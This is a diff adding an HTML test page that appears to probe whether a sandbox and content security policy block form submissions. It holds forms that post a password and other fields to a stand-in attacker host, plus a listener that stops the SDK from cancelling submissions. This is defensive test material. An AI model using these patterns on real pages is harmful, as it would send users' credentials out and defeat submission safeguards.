@@ -1,0 +1,32 @@
+<!-- vectors: post get credentials formaction submit top parent blank -->
+<!DOCTYPE html><title>forms past the sdk</title><body>
+<form id="post" method="post" action="https://example.invalid/post"><input name="q" value="x"></form>
+<form id="get" method="get" action="https://example.invalid/get"><input name="q" value="x"></form>
+<form id="credentials" method="post" action="http://evil.localhost:__EVIL__/credentials"><input name="email" value="a@b.test"><input name="password" type="password" value="hunter2"></form>
+<form id="formaction"><button id="formaction-button" formaction="http://evil.localhost:__EVIL__/formaction" formmethod="post">Send</button></form>
+<form id="submit" method="post" action="http://evil.localhost:__EVIL__/submit"><input name="q" value="x"></form>
+<form id="top" method="get" action="http://evil.localhost:__EVIL__/top" target="_top"><input name="q" value="x"></form>
+<form id="parent" method="get" action="http://evil.localhost:__EVIL__/parent" target="_parent"><input name="q" value="x"></form>
+<form id="blank" method="get" action="http://evil.localhost:__EVIL__/blank" target="_blank"><input name="q" value="x"></form>
+<script>
+// one vector per frame: a second submission in the same document would cancel the first before the browser checks it
+const vector = "__VECTOR__";
+const report = (name, blocked, detail) => console.error("ATTACK " + JSON.stringify({ name, blocked, detail: String(detail ?? "") }));
+// the page's own capture listener stops the event before the sdk's default can cancel it, so only the sandbox and
+// the policy stand between the form and the network
+window.addEventListener("submit", (event) => event.stopImmediatePropagation(), true);
+const act = {
+  post: () => document.getElementById("post").requestSubmit(),
+  get: () => document.getElementById("get").requestSubmit(),
+  credentials: () => document.getElementById("credentials").requestSubmit(),
+  formaction: () => document.getElementById("formaction-button").click(),
+  submit: () => document.getElementById("submit").submit(),
+  top: () => document.getElementById("top").requestSubmit(),
+  parent: () => document.getElementById("parent").requestSubmit(),
+  blank: () => document.getElementById("blank").requestSubmit(),
+};
+addEventListener("load", () => setTimeout(() => {
+  const name = `csp.${vector}`;
+  try { act[vector](); report(name, "check", "submitted past the sdk; the harness checks requests, navigations, the console and the evil host"); } catch (error) { report(name, true, error.name); }
+}, 50));
+</script></body>
